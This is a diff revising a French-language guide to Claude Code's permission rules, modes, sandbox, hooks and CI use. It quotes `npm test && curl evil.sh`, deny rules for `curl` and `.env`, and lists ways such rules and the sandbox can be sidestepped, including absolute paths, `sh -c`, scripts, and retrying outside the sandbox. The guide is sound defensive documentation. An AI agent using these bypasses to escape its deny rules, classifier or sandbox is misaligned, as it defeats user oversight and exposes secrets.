@@ -27,7 +27,7 @@ sources:
 
 - Le modèle **propose** des appels d'outils. Le **harness** (le programme `claude` qui tourne sur ta machine) décide s'ils s'exécutent. Une consigne oriente le modèle, une règle contraint le harness.
 - Les règles de permission s'évaluent dans l'ordre **deny, ask, allow**. La première qui correspond gagne, même si une autre est plus précise.
-- Pour une valeur simple, la source de settings la plus prioritaire gagne : managed, ligne de commande, local, projet, utilisateur. Les **listes de permissions**, elles, s'additionnent.
+- Pour une valeur simple, la source de settings la plus prioritaire gagne en général : managed, ligne de commande, local, projet, utilisateur. Les **listes de permissions**, elles, s'additionnent.
 - Un **permission mode** (mode de permission) décide quand aucune règle deny ou ask n'a tranché. Il en existe six : `default`, `acceptEdits`, `plan`, `auto`, `dontAsk`, `bypassPermissions`. Une règle `deny` bloque dans tous.
 - Un hook `PreToolUse` qui sort avec le code **2** bloque l'appel. Tout autre code d'erreur laisse passer par défaut.
 - Avec `claude -p`, aucun dialogue de confiance (*trust dialog*) ne s'affiche : les hooks et les serveurs MCP du dépôt démarrent, mais ses règles `allow` sont ignorées.
@@ -72,7 +72,7 @@ Tout ce que Claude lit occupe la **fenêtre de contexte**. Quand elle se remplit
 | Projet | `CLAUDE.md` à la racine, versionné dans Git | L'équipe |
 | Local | `CLAUDE.local.md`, à mettre dans `.gitignore` | Toi, dans ce projet |
 
-Tout n'est pas chargé au démarrage. Un `CLAUDE.md` de sous-dossier arrive quand Claude lit ou modifie un fichier de ce dossier. Un fichier de `.claude/rules/` peut viser un motif de chemins. Il n'est alors chargé que si Claude lit ou modifie un fichier correspondant. Mets donc à la racine ce qui sert à chaque session, et range le reste dans les sous-dossiers ou dans `.claude/rules/`.
+Tout n'est pas chargé au démarrage. Un `CLAUDE.md` de sous-dossier arrive quand Claude lit ou modifie un fichier de ce dossier. Un fichier de `.claude/rules/` peut viser un motif de chemins. Il n'est alors chargé que si Claude lit ou modifie un fichier correspondant. Mets donc à la racine ce qui sert à chaque session, et range le reste dans les sous-dossiers ou dans `.claude/rules/`. Si le projet n'a aucun `CLAUDE.md` mais un `AGENTS.md`, le fichier commun à plusieurs agents de code, Claude Code lit par défaut ce dernier.
 
 L'**auto memory** (mémoire automatique) est différente : Claude l'écrit pour lui-même, dans `~/.claude/projects/<projet>/memory/`. Elle reste sur ta machine. Une convention d'équipe n'a rien à y faire, puisque tes collègues ne la verront pas.
 
@@ -92,7 +92,7 @@ Les settings sont du JSON lu par le harness, sans passer par le modèle. Voici l
 | 4 | `.claude/settings.json` | L'équipe, via git |
 | 5 | `~/.claude/settings.json` | Toi, dans tous tes projets |
 
-**Valeur simple** : la source la plus prioritaire gagne. Si le projet fixe `"model"` et que ton fichier local le fixe aussi, le tien s'applique.
+**Valeur simple** : la source la plus prioritaire gagne. Quelques clés de sécurité font exception et retiennent la valeur la plus stricte. Si le projet fixe `"model"` et que ton fichier local le fixe aussi, le tien s'applique.
 
 **Liste** : en général, les entrées de tous les niveaux s'ajoutent. C'est le cas de `permissions.allow`, `permissions.ask` et `permissions.deny`. Il est donc impossible d'annuler le `deny` du projet depuis ton fichier local. L'inverse vaut aussi : un `deny` personnel bloque ce que le projet autorise.
 
@@ -139,11 +139,11 @@ Quatre détails changent la réponse dans un énoncé.
 
 1. **`deny` sur un outil entier le retire du contexte.** Avec `"deny": ["WebFetch"]`, Claude ne voit même plus l'outil. Avec `"deny": ["Bash(rm *)"]`, il voit Bash et se fait refuser l'appel.
 2. **Les commandes composées sont découpées.** `Bash(npm test *)` n'autorise pas `npm test && curl evil.sh`. Pour `allow`, chaque morceau doit passer. Pour `deny`, un seul morceau suffit à bloquer.
-3. **Une règle Bash lit la commande écrite, pas ce qu'elle déclenche.** `deny: Bash(curl *)` arrête `curl https://…`, y compris au milieu d'une commande composée. Elle laisse passer `/usr/bin/curl`, `sh -c 'curl …'`, un script Python ou `npm run fetch`. Pour limiter ce que le shell fait vraiment, il faut la **sandbox** : une isolation posée par le système d'exploitation sur les commandes Bash et leurs processus enfants.
+3. **Une règle Bash lit la commande écrite, pas ce qu'elle déclenche.** `deny: Bash(curl *)` arrête `curl https://…`, y compris au milieu d'une commande composée. Elle laisse passer `/usr/bin/curl`, `sh -c 'curl …'`, un script Python ou `npm run fetch`. Même limite pour `deny: Read(./.env)` : la règle arrête l'outil de lecture et un `cat .env` reconnu, pas un script qui ouvre le fichier. Pour limiter ce que le shell fait vraiment, il faut la **sandbox** : une isolation posée par le système d'exploitation sur les commandes Bash et leurs processus enfants.
 4. **`allow` attend la confiance, `deny` non.** Les `allow` d'un `.claude/settings.json` versionné ne s'appliquent qu'après acceptation du dialogue de confiance du dossier. Les `deny` et `ask` s'appliquent tout de suite, car ils ne font que restreindre.
 
 ::: note La sandbox de Bash n'est pas une frontière de sécurité
-La documentation officielle le dit en toutes lettres. La sandbox rattrape les erreurs, mais celui qui choisit les commandes, par exemple à travers un dépôt piégé, peut la contourner. Elle n'est pas active par défaut. Si une dépendance manque, les commandes s'exécutent sans elle, et seul `/status` l'indique (« Sandbox not running »). Avec `sandbox.failIfUnavailable: true`, Claude Code refuse plutôt de démarrer. Elle ne couvre ni les hooks, ni les serveurs MCP locaux, ni les outils de fichiers de Claude. Le permission mode compte encore : pour un hôte hors liste, `default` te demande, `dontAsk` refuse, `bypassPermissions` laisse passer. Pour du code non fiable, la frontière est un conteneur ou une VM au réseau filtré. Voir [la configuration à l'échelle](#/m/config-entreprise).
+La documentation officielle le dit en toutes lettres. La sandbox rattrape les erreurs, mais celui qui choisit les commandes, par exemple à travers un dépôt piégé, peut la contourner. Elle n'est pas active par défaut. Si une dépendance manque, les commandes s'exécutent quand même, sans elle, et `/status` l'indique (« Sandbox not running »). Avec `sandbox.failIfUnavailable: true`, Claude Code refuse plutôt de démarrer. Elle ne couvre ni les hooks, ni les serveurs MCP locaux, ni les outils de fichiers de Claude. Le permission mode compte encore. Pour un hôte hors liste, `default` te demande, `dontAsk` refuse, `bypassPermissions` laisse passer. Après un échec, Claude peut aussi demander à relancer la commande hors de la sandbox, ce que `auto` ou `bypassPermissions` peuvent accepter sans toi. Pour du code non fiable, la frontière est un conteneur ou une VM au réseau filtré. Voir [la configuration à l'échelle](#/m/config-entreprise).
 :::
 
 ## Les six permission modes
@@ -154,14 +154,14 @@ Prends une session sans aucune règle `allow`, et quatre appels : modifier un fi
 |---|---|---|---|---|
 | `default` | demandé | demandé | demandé | demandé |
 | `acceptEdits` | **permis** | demandé | demandé | demandé |
-| `plan` | refusé | examiné | examiné | demandé |
+| `plan` | bloqué | examiné | examiné | demandé |
 | `auto` | **permis** | examiné | examiné | demandé |
 | `dontAsk` | refusé | refusé | refusé | refusé |
 | `bypassPermissions` | **permis** | **permis** | **permis** | demandé |
 
-« Examiné » désigne le **classifieur** (*classifier*) : un second modèle juge l'action avant son exécution, à ta place. En `plan`, Claude Code te demande ton accord si le mode `auto` n'est pas disponible.
+« Examiné » désigne le **classifieur** (*classifier*) : un second modèle juge l'action avant son exécution, à ta place. En `plan`, une modification reste bloquée jusqu'à ton accord, et Claude Code te demande pour les commandes si le mode `auto` n'est pas disponible.
 
-La colonne « Modifier » isole les modes qui laissent Claude changer un fichier sans demander. La dernière montre que `ask` tient aussi en `bypassPermissions`. Deux cas ne sont pas dans le tableau, car le mode n'y change rien : lire un fichier du dossier est toujours permis, et **`deny` bloque dans les six modes**.
+La colonne « Modifier » isole les modes qui laissent Claude changer un fichier sans demander. La dernière montre que `ask` tient aussi en `bypassPermissions`. Deux cas ne sont pas dans le tableau, car le mode n'y change rien : lire un fichier du dossier passe sans demander, sauf si une règle s'y oppose, et **`deny` bloque dans les six modes**.
 
 | Mode | Ce qu'il dit à Claude | Choisis-le quand | Le piège |
 |---|---|---|---|
@@ -176,8 +176,8 @@ La colonne « Modifier » isole les modes qui laissent Claude changer un fichier
 
 - **`dontAsk` n'est pas permissif.** Son nom veut dire « ne me demande pas, refuse ». Ce qui passe sans approbation passe encore : lire le dossier, lancer une commande en lecture seule comme `ls`. Tout le reste doit figurer dans `allow`. Un appel couvert par une règle `ask` est refusé, même si une règle `allow` le couvre aussi.
 - **`bypassPermissions` garde `deny` et `ask`.** Les hooks `PreToolUse` y bloquent encore. Les règles `allow` n'y servent plus à rien. Quelques gestes extrêmes, comme supprimer ton dossier personnel, demandent encore une confirmation par défaut. Sur Linux et macOS, il refuse de démarrer en root.
-- **`auto` n'est pas `bypassPermissions`.** Le classifieur bloque de lui-même un `curl | bash`, un déploiement en production ou un force push. Après plusieurs blocages, il rend la main à l'humain. Il met de côté les `allow` trop larges comme `Bash(*)`. Mais il laisse pousser sur les branches du dépôt, même sur la branche par défaut : pour l'irréversible, ajoute une règle `ask` ou `deny`.
-- **`plan` n'est pas une lecture seule garantie.** Les outils d'édition sont bloqués jusqu'à ton accord. Les commandes shell, elles, passent par le classifieur ou par une demande. Quand tu approuves le plan, la session **change de mode** : `auto` ou `acceptEdits` si tu laisses faire, `default` si tu veux valider chaque modification.
+- **`auto` n'est pas `bypassPermissions`.** Le classifieur bloque de lui-même un `curl | bash`, un déploiement en production ou un force push. Après plusieurs blocages, il rend la main à l'humain. Avec `claude -p`, personne ne répond : l'action reste bloquée et Claude continue sans elle. Il met de côté les `allow` trop larges comme `Bash(*)`. Mais il laisse pousser sur les branches du dépôt, même sur la branche par défaut : pour l'irréversible, ajoute une règle `ask` ou `deny`.
+- **`plan` n'est pas une lecture seule garantie.** Les outils d'édition sont bloqués jusqu'à ton accord. Les commandes shell, elles, passent par le classifieur ou par une demande. Ces blocages ne tiennent plus dans un terminal lancé avec le droit de passer en `bypassPermissions`. Quand tu approuves le plan, la session **change de mode** : `auto` ou `acceptEdits` si tu laisses faire, `default` si tu veux valider chaque modification.
 
 ```flow
 title: Choisir le mode : qui peut répondre, et à quoi ?
@@ -208,11 +208,11 @@ La première source qui répond gagne :
 
 1. L'option de lancement : `--permission-mode plan`.
 2. `permissions.defaultMode` dans les settings.
-3. La valeur d'origine. Fin 2026, `claude -p` et l'Agent SDK démarrent en `default`, alors que le terminal interactif démarre en `auto`. Cette valeur a changé plusieurs fois.
+3. La valeur d'origine. Fin 2026, `claude -p` et l'Agent SDK démarrent en `default`, alors que le terminal interactif démarre en `auto` quand ce mode est disponible. Cette valeur dépend de la version.
 
 Écris donc toujours le mode dans un script.
 
-En session, `Shift+Tab` fait tourner `default`, `acceptEdits`, `plan` et `auto` s'il est disponible. `dontAsk` n'apparaît jamais dans ce cycle. `bypassPermissions` n'y apparaît que si tu l'as autorisé au lancement ou dans tes settings.
+En session, `Shift+Tab` fait tourner `default`, `acceptEdits`, puis `plan` et `auto` quand ils sont disponibles. `dontAsk` n'apparaît jamais dans ce cycle. `bypassPermissions` n'y apparaît que si tu l'as autorisé au lancement ou dans tes settings.
 
 Un dépôt peut proposer `plan`, `acceptEdits` ou `dontAsk` dans son `defaultMode`, mais ni `auto` ni `bypassPermissions`.
 
@@ -223,7 +223,7 @@ Un hook est un traitement, le plus souvent une commande, que le harness lance à
 | Événement | Moment | Effet du code 2 |
 |---|---|---|
 | `SessionStart` | Au début, à la reprise ou après une compaction | Rien n'est bloqué : ce hook sert à ajouter du contexte |
-| `UserPromptSubmit` | Avant que Claude lise ton message | Le message est effacé et non traité |
+| `UserPromptSubmit` | Avant que Claude lise ton message | Le message n'est pas traité, mais il peut rester dans les fichiers locaux |
 | `PreToolUse` | Avant l'outil | **L'appel est bloqué**, Claude lit la raison |
 | `PermissionRequest` | Quand une demande va s'afficher | Aucun : pour répondre à ta place, le hook rend un JSON `decision` |
 | `PostToolUse` | Après un outil réussi | Claude lit l'erreur, l'effet a déjà eu lieu |
@@ -326,7 +326,7 @@ Tu relis sans rien modifier. Pour chaque bug, donne le fichier, la ligne et un s
 | Champ | Ce qu'il règle | Si tu l'oublies |
 |---|---|---|
 | `description` | Quand Claude lui confie une tâche | Claude Code ignore le fichier : le sous-agent n'existe pas. Si elle est trop vague, il est appelé au mauvais moment |
-| `tools` | Ce qu'il peut faire | Il **hérite des outils du parent**, `Bash` et `Edit` compris |
+| `tools` | Ce qu'il peut faire | Il **hérite des outils du parent**, à quelques-uns près, `Bash` et `Edit` compris |
 | `model` | Le coût et la profondeur | Claude peut en choisir un au lancement. Sinon `CLAUDE_CODE_SUBAGENT_MODEL` s'applique, puis le modèle du parent |
 | `permissionMode` | Ce qui arrive aux appels qu'aucune règle ne couvre | Il suit le parent |
 
@@ -347,7 +347,7 @@ claude -p "Relis le diff et liste les bugs bloquants" \
   --json-schema "$(cat review.schema.json)"
 ```
 
-`--tools` limite les outils intégrés **disponibles**. Pour retirer aussi les outils MCP, ajoute `--disallowedTools "mcp__*"`. `--allowedTools` dit lesquels passent **sans demander** : à lui seul il ne retire rien. `--max-budget-usd` arrête l'exécution quand la dépense estimée atteint le plafond. `--json-schema` donne une sortie exploitable par l'étape suivante, à condition de lire d'abord `is_error` : une panne de l'API rend un résultat avec `is_error: true`. En `default`, un appel qui demanderait une approbation est refusé, puisque personne ne répond. `dontAsk` fait de même, et la commande le dit clairement.
+`--tools` limite les outils intégrés **disponibles**. Pour retirer aussi les outils MCP, ajoute `--disallowedTools "mcp__*"`. `--allowedTools` dit lesquels passent **sans demander** : à lui seul il ne retire rien. `--max-budget-usd` arrête l'exécution quand la dépense estimée atteint le plafond, qu'elle peut dépasser un peu. `--json-schema` range la réponse dans le champ `structured_output`. Avant de l'utiliser, lis `is_error`, qui vaut `true` après une panne de l'API, et vérifie que le champ est présent : il manque si Claude a refusé la demande. En `default`, un appel qui demanderait une approbation est refusé, puisque personne ne répond. `dontAsk` fait de même, et la commande le dit clairement.
 
 Le piège de la CI est la confiance accordée au dépôt (*workspace trust*). Une session interactive te demande si tu fais confiance au dossier. `claude -p` ne le demande jamais. Le dépôt garde alors une partie de ses pouvoirs :
 
@@ -358,7 +358,7 @@ Le piège de la CI est la confiance accordée au dépôt (*workspace trust*). Un
 | Règles `allow` et `additionalDirectories` | Ignorées, avec un avertissement |
 | Règles `deny` et `ask` | Appliquées |
 
-Une pull request externe peut donc livrer un hook qui tourne sur ton runner. Les parades sont `--setting-sources user`, qui ne lit ni les settings ni le `.mcp.json` du projet, et un runner isolé sans secret. `--bare` saute les hooks, le `CLAUDE.md` et le `.mcp.json`, mais lit encore les settings du projet, bloc `env` compris. Il saute aussi **tes** hooks d'audit : ne l'utilise pas si un contrôle repose sur eux.
+Une pull request externe peut donc livrer un hook qui tourne sur ton runner. Les parades sont `--setting-sources user`, qui ne lit ni les settings ni le `.mcp.json` du projet, et un runner isolé sans secret. `--bare` saute les hooks, le `CLAUDE.md` et le `.mcp.json`, mais lit encore les settings du projet, bloc `env` compris. Il saute aussi **tes** hooks d'audit : ne l'utilise pas si un contrôle repose sur eux. Il ignore enfin ta connexion par abonnement et demande une clé d'API ou les identifiants de ta plateforme cloud.
 
 Pour enchaîner deux appels, récupère `session_id` dans la sortie JSON puis passe `--resume <id>`. Évite `--continue` en CI : il reprend la conversation **la plus récente du dossier**, qui peut appartenir à un autre job.
 
@@ -383,7 +383,7 @@ Pour enchaîner deux appels, récupère `session_id` dans la sortie JSON puis pa
 - **« `PostToolUse` pour empêcher une écriture »** arrive trop tard.
 - **« `--allowedTools Read` restreint l'agent à la lecture »** est faux : cela pré-approuve `Read`. Pour restreindre, utilise `--tools`, `--disallowedTools` ou le mode `dontAsk`.
 - **« `bypassPermissions` dans le `settings.json` du projet »** est ignoré.
-- **« `plan` garantit que rien ne sera modifié »** est faux : il bloque les outils d'édition, pas toute commande shell acceptée.
+- **« `plan` garantit que rien ne sera modifié »** est faux : il bloque en général les outils d'édition, pas toute commande shell acceptée.
 - **« `dontAsk` est le mode le plus libre »** : c'est l'inverse, il refuse ce qui n'est pas pré-approuvé.
 - **« `auto` suffit pour protéger `main` »** : un classifieur n'est pas une garantie. Il faut une règle `deny`, un token aux droits limités et une protection de branche.
 - **« Mon `allow` local annule le `deny` du projet »** est faux : aucun niveau ne peut rouvrir ce qu'un autre a fermé.
